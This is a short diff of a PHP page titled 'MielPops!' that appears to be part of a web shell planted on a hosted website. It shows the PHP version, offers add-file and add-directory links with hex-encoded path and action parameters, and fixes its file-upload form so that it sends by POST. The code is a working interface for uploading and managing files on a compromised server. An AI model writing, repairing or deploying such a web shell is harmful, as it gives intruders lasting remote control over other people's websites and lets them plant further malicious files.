@@ -39,8 +39,8 @@ MielPops!
 <li>PHP Version : <span style=color:white>8.3.8</span></li>
 <li>Add File : <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?p=2f73697465732f7072656d69756d2d73706f742e636f6d2f777777&amp;a=6e657746696c65" class=ohct>Submit</a></li>
 <li>Add Directory : <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?p=2f73697465732f7072656d69756d2d73706f742e636f6d2f777777&amp;a=6e6577446972" class=ohct>Submit</a></li>
-<li><form method=get enctype=multipart/form-data style=padding:0.10rem;display:inline-block>
-<input type=file name=f[] value>
+<li><form method=POST enctype=multipart/form-data style=padding:0.10rem;display:inline-block>
+<input type=file name=f value>
 <input type=submit value=Upload name=submit class=ohct>
  
 </form></li>
